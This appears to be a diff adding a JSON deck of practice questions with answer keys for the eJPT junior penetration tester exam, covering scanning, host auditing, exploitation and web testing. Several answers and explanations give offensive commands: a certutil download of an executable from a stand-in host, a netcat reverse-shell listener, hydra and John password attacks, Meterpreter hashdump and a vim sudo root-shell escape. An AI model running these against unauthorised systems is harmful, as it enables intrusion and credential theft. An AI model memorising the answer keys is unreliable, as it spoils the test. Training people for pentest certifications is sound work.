@@ -1,0 +1,978 @@
+{
+  "$schema": "../schema/deck.schema.json",
+  "schema": "sparkquill.deck/1",
+  "id": "ejpt",
+  "title": "INE eJPT (Junior Penetration Tester)",
+  "description": "Original practice questions weighted like the four eJPT domains: assessment methodologies, host and network auditing, host and network penetration testing, and web applications. The exam is hands-on, so many answers are typed commands. Not affiliated with or endorsed by INE.",
+  "tags": [
+    "cybersecurity",
+    "pentest",
+    "ine",
+    "ejpt"
+  ],
+  "questions": [
+    {
+      "id": "q1",
+      "type": "multiple-choice",
+      "prompt": "You are on the local network 192.0.2.0/24 and want a quick list of live hosts. Which tool finds hosts even when they block ping?",
+      "choices": [
+        {
+          "id": "A",
+          "text": "curl"
+        },
+        {
+          "id": "B",
+          "text": "arp-scan"
+        },
+        {
+          "id": "C",
+          "text": "traceroute"
+        },
+        {
+          "id": "D",
+          "text": "whois"
+        }
+      ],
+      "answer": "B",
+      "category": "Assessment Methodologies",
+      "difficulty": "entry",
+      "explanation": "A host has to answer ARP to use the local network at all. Beyond the router, ARP doesn't work."
+    },
+    {
+      "id": "q2",
+      "type": "command",
+      "prompt": "Type the nmap command that finds the service versions on 192.0.2.15.",
+      "shell": "$",
+      "accept": [
+        "nmap -sV 192.0.2.15",
+        "sudo nmap -sV 192.0.2.15",
+        "nmap 192.0.2.15 -sV",
+        "sudo nmap 192.0.2.15 -sV"
+      ],
+      "language": "bash",
+      "category": "Assessment Methodologies",
+      "difficulty": "entry",
+      "explanation": "Versions lead to known flaws. Without -p this covers the 1000 most common TCP ports only."
+    },
+    {
+      "id": "q3",
+      "type": "command",
+      "prompt": "Type the nmap command that runs the default scripts and version detection on ports 80 and 445 of 192.0.2.15. Give -sC, -sV and -p in that order.",
+      "shell": "$",
+      "accept": [
+        "nmap -sC -sV -p 80,445 192.0.2.15",
+        "nmap -sC -sV -p80,445 192.0.2.15",
+        "nmap -sC -sV -p 445,80 192.0.2.15",
+        "nmap -sC -sV -p445,80 192.0.2.15",
+        "nmap -sCV -p 80,445 192.0.2.15",
+        "nmap -sCV -p80,445 192.0.2.15",
+        "sudo nmap -sC -sV -p 80,445 192.0.2.15",
+        "sudo nmap -sC -sV -p80,445 192.0.2.15"
+      ],
+      "language": "bash",
+      "category": "Assessment Methodologies",
+      "difficulty": "intermediate",
+      "explanation": "First find all open ports, then run this slower scan on those ports only."
+    },
+    {
+      "id": "q4",
+      "type": "multiple-choice",
+      "prompt": "What does this result suggest about the operating system?",
+      "choices": [
+        {
+          "id": "A",
+          "text": "It is probably Windows"
+        },
+        {
+          "id": "B",
+          "text": "It is probably a printer"
+        },
+        {
+          "id": "C",
+          "text": "It is probably Linux"
+        },
+        {
+          "id": "D",
+          "text": "It is probably a Cisco router"
+        }
+      ],
+      "answer": "A",
+      "code": "PORT     STATE SERVICE\n135/tcp  open  msrpc\n139/tcp  open  netbios-ssn\n445/tcp  open  microsoft-ds\n3389/tcp open  ms-wbt-server",
+      "category": "Assessment Methodologies",
+      "difficulty": "intermediate",
+      "explanation": "RPC, SMB and RDP together are typical of Windows. Confirm it with -O or the SMB scripts."
+    },
+    {
+      "id": "q5",
+      "type": "multiple-choice",
+      "prompt": "Which tool collects email addresses and subdomains of a company from public sources?",
+      "choices": [
+        {
+          "id": "A",
+          "text": "John the Ripper"
+        },
+        {
+          "id": "B",
+          "text": "Hydra"
+        },
+        {
+          "id": "C",
+          "text": "Netcat"
+        },
+        {
+          "id": "D",
+          "text": "theHarvester"
+        }
+      ],
+      "answer": "D",
+      "category": "Assessment Methodologies",
+      "difficulty": "entry",
+      "explanation": "It asks search engines and public databases, so the target sees nothing. The addresses often reveal how user names are built."
+    },
+    {
+      "id": "q6",
+      "type": "matching",
+      "prompt": "Match each DNS record to what it holds.",
+      "choices": [
+        {
+          "id": "A",
+          "text": "A",
+          "pair": "An IPv4 address"
+        },
+        {
+          "id": "B",
+          "text": "AAAA",
+          "pair": "An IPv6 address"
+        },
+        {
+          "id": "C",
+          "text": "NS",
+          "pair": "The zone's name servers"
+        },
+        {
+          "id": "D",
+          "text": "TXT",
+          "pair": "Free text, such as SPF rules"
+        }
+      ],
+      "decoys": [
+        "A user's password"
+      ],
+      "category": "Assessment Methodologies",
+      "difficulty": "entry",
+      "explanation": "Records often reveal which mail and cloud services a company uses."
+    },
+    {
+      "id": "q7",
+      "type": "multiple-choice",
+      "prompt": "A ping reply arrives with a TTL of 127. What is a fair first guess?",
+      "choices": [
+        {
+          "id": "A",
+          "text": "A host that is 127 hops away"
+        },
+        {
+          "id": "B",
+          "text": "A host behind a VPN"
+        },
+        {
+          "id": "C",
+          "text": "A Linux host one hop away"
+        },
+        {
+          "id": "D",
+          "text": "A Windows host one hop away"
+        }
+      ],
+      "answer": "D",
+      "category": "Assessment Methodologies",
+      "difficulty": "intermediate",
+      "explanation": "Windows usually starts at 128 and Linux at 64, and each router takes off one. The start value can be changed, so treat it as a hint."
+    },
+    {
+      "id": "q8",
+      "type": "ordering",
+      "prompt": "You start on an unknown network. Put the steps in a sensible order.",
+      "choices": [
+        {
+          "id": "A",
+          "text": "Find the live hosts"
+        },
+        {
+          "id": "B",
+          "text": "Find the open ports"
+        },
+        {
+          "id": "C",
+          "text": "Find the services and their versions"
+        },
+        {
+          "id": "D",
+          "text": "Look for known flaws in those versions"
+        },
+        {
+          "id": "E",
+          "text": "Rate how serious each flaw is"
+        }
+      ],
+      "answer": [
+        "A",
+        "B",
+        "C",
+        "D",
+        "E"
+      ],
+      "category": "Assessment Methodologies",
+      "difficulty": "intermediate",
+      "explanation": "Each step narrows the next one down and keeps the amount of traffic small."
+    },
+    {
+      "id": "q9",
+      "type": "command",
+      "prompt": "Type the searchsploit command that looks for exploits for vsftpd 2.3.4.",
+      "shell": "$",
+      "accept": [
+        "searchsploit vsftpd 2.3.4",
+        "searchsploit \"vsftpd 2.3.4\""
+      ],
+      "language": "bash",
+      "category": "Assessment Methodologies",
+      "difficulty": "intermediate",
+      "explanation": "searchsploit works offline on a copy of Exploit-DB. Add -m and the number to copy an exploit to your folder."
+    },
+    {
+      "id": "q10",
+      "type": "multiple-choice",
+      "prompt": "Which is active reconnaissance?",
+      "choices": [
+        {
+          "id": "A",
+          "text": "Reading the domain's WHOIS record"
+        },
+        {
+          "id": "B",
+          "text": "Reading the company's page on a social network"
+        },
+        {
+          "id": "C",
+          "text": "Looking at an old copy in the Wayback Machine"
+        },
+        {
+          "id": "D",
+          "text": "Asking the target's web server for robots.txt"
+        }
+      ],
+      "answer": "D",
+      "category": "Assessment Methodologies",
+      "difficulty": "intermediate",
+      "explanation": "Active means that your packets reach the target, so its logs can show you."
+    },
+    {
+      "id": "q11",
+      "type": "command",
+      "prompt": "You have a shell on a Linux host. Type the command that shows the kernel version and architecture along with all other system names.",
+      "shell": "$",
+      "accept": [
+        "uname -a"
+      ],
+      "language": "bash",
+      "category": "Host & Network Auditing",
+      "difficulty": "entry",
+      "explanation": "The kernel version tells you whether a kernel exploit might fit. Try the safer ways first, because these can crash the host."
+    },
+    {
+      "id": "q12",
+      "type": "multiple-choice",
+      "prompt": "Which file on Linux lists the user accounts and can be read by everyone?",
+      "choices": [
+        {
+          "id": "A",
+          "text": "/etc/shadow"
+        },
+        {
+          "id": "B",
+          "text": "/etc/passwd"
+        },
+        {
+          "id": "C",
+          "text": "/root/.bash_history"
+        },
+        {
+          "id": "D",
+          "text": "/etc/sudoers"
+        }
+      ],
+      "answer": "B",
+      "category": "Host & Network Auditing",
+      "difficulty": "entry",
+      "explanation": "It lists names, IDs, home folders and shells. The hashes are in /etc/shadow, which only root can read."
+    },
+    {
+      "id": "q13",
+      "type": "multiple-choice",
+      "prompt": "What does this line from /etc/shadow tell you?",
+      "choices": [
+        {
+          "id": "A",
+          "text": "The account has no password"
+        },
+        {
+          "id": "B",
+          "text": "The password is hashed with SHA-512"
+        },
+        {
+          "id": "C",
+          "text": "The account is locked"
+        },
+        {
+          "id": "D",
+          "text": "The password is stored in plain text"
+        }
+      ],
+      "answer": "B",
+      "code": "ada:$6$kQ3xZp1v$Zb1...:19700:0:99999:7:::",
+      "category": "Host & Network Auditing",
+      "difficulty": "intermediate",
+      "explanation": "$6$ is SHA-512 crypt, $1$ is MD5 crypt and $y$ is yescrypt. A locked account has ! or * there."
+    },
+    {
+      "id": "q14",
+      "type": "matching",
+      "prompt": "Match each Windows command to what it shows.",
+      "choices": [
+        {
+          "id": "A",
+          "text": "systeminfo",
+          "pair": "OS version and installed hotfixes"
+        },
+        {
+          "id": "B",
+          "text": "net user",
+          "pair": "Local user accounts"
+        },
+        {
+          "id": "C",
+          "text": "ipconfig /all",
+          "pair": "Network cards and DNS servers"
+        },
+        {
+          "id": "D",
+          "text": "route print",
+          "pair": "The routing table"
+        },
+        {
+          "id": "E",
+          "text": "net localgroup administrators",
+          "pair": "Who has admin rights"
+        }
+      ],
+      "category": "Host & Network Auditing",
+      "difficulty": "intermediate",
+      "explanation": "route print and ipconfig often reveal a second network, which is where a pivot starts."
+    },
+    {
+      "id": "q15",
+      "type": "command",
+      "prompt": "You want to send files to a target. Type the Python 3 command that serves the current folder over HTTP on port 8000.",
+      "shell": "$",
+      "accept": [
+        "python3 -m http.server 8000",
+        "python3 -m http.server",
+        "python -m http.server 8000",
+        "python -m http.server"
+      ],
+      "language": "bash",
+      "category": "Host & Network Auditing",
+      "difficulty": "entry",
+      "explanation": "8000 is the default port. Stop the server when you're done, because anyone on the network can read the folder."
+    },
+    {
+      "id": "q16",
+      "type": "command",
+      "prompt": "On a Windows target, type the certutil command that downloads http://192.0.2.5:8000/a.exe and saves it as a.exe. Use -urlcache, -f in that order.",
+      "shell": "C:\\>",
+      "accept": [
+        "certutil -urlcache -f http://192.0.2.5:8000/a.exe a.exe",
+        "certutil.exe -urlcache -f http://192.0.2.5:8000/a.exe a.exe",
+        "certutil -urlcache -split -f http://192.0.2.5:8000/a.exe a.exe"
+      ],
+      "language": "text",
+      "category": "Host & Network Auditing",
+      "difficulty": "intermediate",
+      "explanation": "certutil is meant for certificates. Security tools know this trick well and often raise an alert."
+    },
+    {
+      "id": "q17",
+      "type": "multiple-choice",
+      "prompt": "Which Meterpreter command prints the local password hashes on a Windows host where you have SYSTEM rights?",
+      "choices": [
+        {
+          "id": "A",
+          "text": "getuid"
+        },
+        {
+          "id": "B",
+          "text": "sysinfo"
+        },
+        {
+          "id": "C",
+          "text": "ps"
+        },
+        {
+          "id": "D",
+          "text": "hashdump"
+        }
+      ],
+      "answer": "D",
+      "category": "Host & Network Auditing",
+      "difficulty": "intermediate",
+      "explanation": "getuid shows who you are, sysinfo describes the host and ps lists the processes."
+    },
+    {
+      "id": "q18",
+      "type": "multiple-choice",
+      "prompt": "What do you learn from this output on a compromised host?",
+      "choices": [
+        {
+          "id": "A",
+          "text": "It is connected to a second network"
+        },
+        {
+          "id": "B",
+          "text": "It has no route to the internet or to other hosts"
+        },
+        {
+          "id": "C",
+          "text": "It uses DHCP on both cards"
+        },
+        {
+          "id": "D",
+          "text": "Its firewall is turned off"
+        }
+      ],
+      "answer": "A",
+      "code": "$ ip -br a\nlo    UNKNOWN  127.0.0.1/8\neth0  UP       192.0.2.15/24\neth1  UP       10.10.20.4/24",
+      "category": "Host & Network Auditing",
+      "difficulty": "intermediate",
+      "explanation": "A host with two networks can carry you into the one that you can't reach from outside. Check that 10.10.20.0/24 is in scope."
+    },
+    {
+      "id": "q19",
+      "type": "command",
+      "prompt": "Type the grep command that searches /var/www for the word password. Search all subfolders and ignore upper and lower case, with the options as -ri.",
+      "shell": "$",
+      "accept": [
+        "grep -ri password /var/www",
+        "grep -ri password /var/www/",
+        "grep -ri \"password\" /var/www",
+        "grep -ri 'password' /var/www",
+        "grep -ri \"password\" /var/www/",
+        "grep -ri 'password' /var/www/",
+        "grep -ir password /var/www"
+      ],
+      "language": "bash",
+      "category": "Host & Network Auditing",
+      "difficulty": "intermediate",
+      "explanation": "Configuration files of web applications often hold the database password, and people use the same one elsewhere."
+    },
+    {
+      "id": "q20",
+      "type": "multiple-choice",
+      "prompt": "Which files are worth reading for passwords in a Linux user's home folder?",
+      "choices": [
+        {
+          "id": "A",
+          "text": "The wallpaper and the desktop icons"
+        },
+        {
+          "id": "B",
+          "text": ".bash_history and .ssh/id_rsa"
+        },
+        {
+          "id": "C",
+          "text": ".cache and .local"
+        },
+        {
+          "id": "D",
+          "text": ".profile and .face"
+        }
+      ],
+      "answer": "B",
+      "category": "Host & Network Auditing",
+      "difficulty": "entry",
+      "explanation": "People type passwords into commands, and an unprotected private key opens other hosts."
+    },
+    {
+      "id": "q21",
+      "type": "ordering",
+      "prompt": "Put the steps of using an exploit in Metasploit in order.",
+      "choices": [
+        {
+          "id": "A",
+          "text": "search for the exploit"
+        },
+        {
+          "id": "B",
+          "text": "use the module"
+        },
+        {
+          "id": "C",
+          "text": "set RHOSTS and LHOST"
+        },
+        {
+          "id": "D",
+          "text": "check whether the target is vulnerable"
+        },
+        {
+          "id": "E",
+          "text": "run the exploit"
+        }
+      ],
+      "answer": [
+        "A",
+        "B",
+        "C",
+        "D",
+        "E"
+      ],
+      "category": "Host & Network Penetration Testing",
+      "difficulty": "entry",
+      "explanation": "'show options' lists what must be set. Not every module supports 'check'."
+    },
+    {
+      "id": "q22",
+      "type": "multiple-choice",
+      "prompt": "Why does a reverse shell often work where a bind shell doesn't?",
+      "choices": [
+        {
+          "id": "A",
+          "text": "Firewalls usually allow outgoing connections"
+        },
+        {
+          "id": "B",
+          "text": "A bind shell only works on Linux"
+        },
+        {
+          "id": "C",
+          "text": "A reverse shell needs no payload"
+        },
+        {
+          "id": "D",
+          "text": "A reverse shell is always encrypted by the target"
+        }
+      ],
+      "answer": "A",
+      "category": "Host & Network Penetration Testing",
+      "difficulty": "intermediate",
+      "explanation": "With a bind shell you connect to a new port on the target, which a firewall often blocks. With a reverse shell the target connects to you."
+    },
+    {
+      "id": "q23",
+      "type": "command",
+      "prompt": "Type the netcat command that listens on port 4444, verbose and without DNS lookups, with the options as -lvnp.",
+      "shell": "$",
+      "accept": [
+        "nc -lvnp 4444",
+        "ncat -lvnp 4444",
+        "netcat -lvnp 4444",
+        "nc -nlvp 4444",
+        "nc -nvlp 4444",
+        "nc -lnvp 4444"
+      ],
+      "language": "bash",
+      "category": "Host & Network Penetration Testing",
+      "difficulty": "entry",
+      "explanation": "Start the listener before you run the exploit, or the shell has nothing to connect to."
+    },
+    {
+      "id": "q24",
+      "type": "command",
+      "prompt": "Type the hydra command that tries the passwords in pass.txt for the user ada over SSH on 192.0.2.15. Give -l first, then -P.",
+      "shell": "$",
+      "accept": [
+        "hydra -l ada -P pass.txt ssh://192.0.2.15",
+        "hydra -l ada -P pass.txt 192.0.2.15 ssh"
+      ],
+      "language": "bash",
+      "category": "Host & Network Penetration Testing",
+      "difficulty": "intermediate",
+      "explanation": "Small letters take one value (-l ada), and capital letters take a list (-P pass.txt). Check for account lockouts first."
+    },
+    {
+      "id": "q25",
+      "type": "command",
+      "prompt": "Type the John the Ripper command that cracks the hashes in hashes.txt with the word list rockyou.txt (both in the current folder).",
+      "shell": "$",
+      "accept": [
+        "john --wordlist=rockyou.txt hashes.txt",
+        "john hashes.txt --wordlist=rockyou.txt",
+        "john -wordlist=rockyou.txt hashes.txt",
+        "john --wordlist=rockyou.txt ./hashes.txt"
+      ],
+      "language": "bash",
+      "category": "Host & Network Penetration Testing",
+      "difficulty": "intermediate",
+      "explanation": "'john --show hashes.txt' prints what it has found. Add --format when John guesses the wrong type."
+    },
+    {
+      "id": "q26",
+      "type": "multiple-choice",
+      "prompt": "You have a Meterpreter session on a host that also sits in 10.10.20.0/24. What lets other Metasploit modules reach that network?",
+      "choices": [
+        {
+          "id": "A",
+          "text": "Restarting Metasploit as root"
+        },
+        {
+          "id": "B",
+          "text": "Running the exploit a second time"
+        },
+        {
+          "id": "C",
+          "text": "Setting LHOST to an address in 10.10.20.0/24"
+        },
+        {
+          "id": "D",
+          "text": "Adding a route through the session with autoroute"
+        }
+      ],
+      "answer": "D",
+      "category": "Host & Network Penetration Testing",
+      "difficulty": "intermediate",
+      "explanation": "'run post/multi/manage/autoroute' adds the route. Tools outside Metasploit also need a SOCKS proxy or a port forward."
+    },
+    {
+      "id": "q27",
+      "type": "command",
+      "prompt": "In Meterpreter, type the portfwd command that forwards your local port 8080 to port 80 on 10.10.20.7. Give -l, -p and -r in that order.",
+      "shell": "meterpreter >",
+      "accept": [
+        "portfwd add -l 8080 -p 80 -r 10.10.20.7"
+      ],
+      "language": "text",
+      "category": "Host & Network Penetration Testing",
+      "difficulty": "advanced",
+      "explanation": "Now http://127.0.0.1:8080 in your browser shows the internal website."
+    },
+    {
+      "id": "q28",
+      "type": "multiple-choice",
+      "prompt": "A public exploit fails. What should you check first in its code?",
+      "choices": [
+        {
+          "id": "A",
+          "text": "The number of comments and empty lines in it"
+        },
+        {
+          "id": "B",
+          "text": "Its fixed addresses, ports and payload"
+        },
+        {
+          "id": "C",
+          "text": "The name of its author"
+        },
+        {
+          "id": "D",
+          "text": "The color of its output"
+        }
+      ],
+      "answer": "B",
+      "category": "Host & Network Penetration Testing",
+      "difficulty": "intermediate",
+      "explanation": "Many exploits have the author's test address built in, and shellcode that connects back to the author. Read every exploit before you run it."
+    },
+    {
+      "id": "q29",
+      "type": "multiple-choice",
+      "prompt": "WannaCry spread in 2017 through a flaw in SMBv1, using an exploit called EternalBlue. Which name should you search for?",
+      "choices": [
+        {
+          "id": "A",
+          "text": "MS08-067"
+        },
+        {
+          "id": "B",
+          "text": "BlueKeep"
+        },
+        {
+          "id": "C",
+          "text": "MS17-010"
+        },
+        {
+          "id": "D",
+          "text": "Zerologon"
+        }
+      ],
+      "answer": "C",
+      "category": "Host & Network Penetration Testing",
+      "difficulty": "intermediate",
+      "explanation": "Microsoft fixed it in bulletin MS17-010, and Metasploit's module has that name too. MS08-067 is an older SMB flaw, and BlueKeep is in Remote Desktop."
+    },
+    {
+      "id": "q30",
+      "type": "command",
+      "prompt": "Type the command that adds the execute permission to the script linpeas.sh for its owner and everyone else (use +x).",
+      "shell": "$",
+      "accept": [
+        "chmod +x linpeas.sh",
+        "chmod +x ./linpeas.sh",
+        "chmod a+x linpeas.sh",
+        "chmod a+x ./linpeas.sh"
+      ],
+      "language": "bash",
+      "category": "Host & Network Penetration Testing",
+      "difficulty": "intermediate",
+      "explanation": "LinPEAS looks for ways to become root. Read its output yourself, because it lists many harmless things as well."
+    },
+    {
+      "id": "q31",
+      "type": "multiple-choice",
+      "prompt": "What does this output of sudo -l let you do?",
+      "choices": [
+        {
+          "id": "A",
+          "text": "Read only the user's own files"
+        },
+        {
+          "id": "B",
+          "text": "Open a root shell from inside vim"
+        },
+        {
+          "id": "C",
+          "text": "Change the password of ada without knowing it"
+        },
+        {
+          "id": "D",
+          "text": "Nothing, because vim is a text editor"
+        }
+      ],
+      "answer": "B",
+      "code": "User ada may run the following commands on web01:\n    (root) NOPASSWD: /usr/bin/vim",
+      "category": "Host & Network Penetration Testing",
+      "difficulty": "intermediate",
+      "explanation": "':!/bin/sh' in vim starts a shell with the rights of vim, here root. GTFOBins lists many programs like this."
+    },
+    {
+      "id": "q32",
+      "type": "multiple-choice",
+      "prompt": "You have found the password of a domain user. Which tool checks quickly on which Windows hosts it works over SMB?",
+      "choices": [
+        {
+          "id": "A",
+          "text": "Gobuster"
+        },
+        {
+          "id": "B",
+          "text": "Wireshark"
+        },
+        {
+          "id": "C",
+          "text": "NetExec"
+        },
+        {
+          "id": "D",
+          "text": "Nikto"
+        }
+      ],
+      "answer": "C",
+      "category": "Host & Network Penetration Testing",
+      "difficulty": "intermediate",
+      "explanation": "NetExec continues the older CrackMapExec. It marks hosts where the user is an administrator."
+    },
+    {
+      "id": "q33",
+      "type": "matching",
+      "prompt": "Match each tool to its main job.",
+      "choices": [
+        {
+          "id": "A",
+          "text": "msfvenom",
+          "pair": "Builds payloads"
+        },
+        {
+          "id": "B",
+          "text": "Hashcat",
+          "pair": "Cracks password hashes"
+        },
+        {
+          "id": "C",
+          "text": "Mimikatz",
+          "pair": "Reads credentials from Windows memory"
+        },
+        {
+          "id": "D",
+          "text": "smbmap",
+          "pair": "Lists shares and your rights on them"
+        }
+      ],
+      "category": "Host & Network Penetration Testing",
+      "difficulty": "intermediate",
+      "explanation": "Know a second tool for each job, because one of them always fails on exam day."
+    },
+    {
+      "id": "q34",
+      "type": "multiple-choice",
+      "prompt": "Your shell on a Linux host has no job control and closes on Ctrl+C. What makes it better?",
+      "choices": [
+        {
+          "id": "A",
+          "text": "Pressing Enter several times"
+        },
+        {
+          "id": "B",
+          "text": "Starting a pseudo-terminal with Python's pty module"
+        },
+        {
+          "id": "C",
+          "text": "Using a different port for the listener"
+        },
+        {
+          "id": "D",
+          "text": "Changing the color scheme and font size of the terminal"
+        }
+      ],
+      "answer": "B",
+      "category": "Host & Network Penetration Testing",
+      "difficulty": "intermediate",
+      "explanation": "python3 -c 'import pty; pty.spawn(\"/bin/bash\")' gives a real terminal. Then su and sudo can ask for a password."
+    },
+    {
+      "id": "q35",
+      "type": "command",
+      "prompt": "Type the gobuster command that looks for folders on http://192.0.2.15 with the word list common.txt. Give -u first, then -w.",
+      "shell": "$",
+      "accept": [
+        "gobuster dir -u http://192.0.2.15 -w common.txt",
+        "gobuster dir -u http://192.0.2.15/ -w common.txt"
+      ],
+      "language": "bash",
+      "category": "Web Application Penetration Testing",
+      "difficulty": "intermediate",
+      "explanation": "Add -x php,txt to look for files with these endings too."
+    },
+    {
+      "id": "q36",
+      "type": "multiple-choice",
+      "prompt": "Which file can point you to folders that a site owner wants search engines to skip?",
+      "choices": [
+        {
+          "id": "A",
+          "text": "favicon.ico"
+        },
+        {
+          "id": "B",
+          "text": "robots.txt"
+        },
+        {
+          "id": "C",
+          "text": "style.css"
+        },
+        {
+          "id": "D",
+          "text": "humans.html"
+        }
+      ],
+      "answer": "B",
+      "category": "Web Application Penetration Testing",
+      "difficulty": "entry",
+      "explanation": "It is a polite request, not protection. Each Disallow line is worth a look."
+    },
+    {
+      "id": "q37",
+      "type": "multiple-choice",
+      "prompt": "What does Nikto do?",
+      "choices": [
+        {
+          "id": "A",
+          "text": "Cracks the passwords of a web server"
+        },
+        {
+          "id": "B",
+          "text": "Checks a web server for known problems"
+        },
+        {
+          "id": "C",
+          "text": "Builds a map of the internal network"
+        },
+        {
+          "id": "D",
+          "text": "Records what users type into a form"
+        }
+      ],
+      "answer": "B",
+      "category": "Web Application Penetration Testing",
+      "difficulty": "intermediate",
+      "explanation": "It looks for old versions, risky files and missing headers. It is loud, so expect it in the logs."
+    },
+    {
+      "id": "q38",
+      "type": "command",
+      "prompt": "Type the wpscan command that lists the users of the WordPress site at http://192.0.2.15. Give --url first, then --enumerate with u.",
+      "shell": "$",
+      "accept": [
+        "wpscan --url http://192.0.2.15 --enumerate u",
+        "wpscan --url http://192.0.2.15/ --enumerate u",
+        "wpscan --url http://192.0.2.15 -e u",
+        "wpscan --url http://192.0.2.15/ -e u"
+      ],
+      "language": "bash",
+      "category": "Web Application Penetration Testing",
+      "difficulty": "intermediate",
+      "explanation": "The user names are half of a login. 'vp' lists vulnerable plugins instead."
+    },
+    {
+      "id": "q39",
+      "type": "multiple-choice",
+      "prompt": "What do you need to know before Hydra can attack a web login form?",
+      "choices": [
+        {
+          "id": "A",
+          "text": "The size of the login page"
+        },
+        {
+          "id": "B",
+          "text": "The version of the browser that most of its users have"
+        },
+        {
+          "id": "C",
+          "text": "The form's fields and the text of a failed login"
+        },
+        {
+          "id": "D",
+          "text": "The name of the site's owner"
+        }
+      ],
+      "answer": "C",
+      "category": "Web Application Penetration Testing",
+      "difficulty": "intermediate",
+      "explanation": "Hydra's http-post-form takes the path, the fields with ^USER^ and ^PASS^, and text that appears only when the login fails."
+    },
+    {
+      "id": "q40",
+      "type": "multiple-choice",
+      "prompt": "You enter {{7*7}} into a name field and the page greets you with 'Hello 49'. What have you found?",
+      "choices": [
+        {
+          "id": "A",
+          "text": "An open redirect"
+        },
+        {
+          "id": "B",
+          "text": "Server-side template injection"
+        },
+        {
+          "id": "C",
+          "text": "Cross-site request forgery"
+        },
+        {
+          "id": "D",
+          "text": "A weak password policy"
+        }
+      ],
+      "answer": "B",
+      "category": "Web Application Penetration Testing",
+      "difficulty": "intermediate",
+      "explanation": "The server ran your input as part of its template. Depending on the engine, this can lead to running commands on the server."
+    }
+  ]
+}
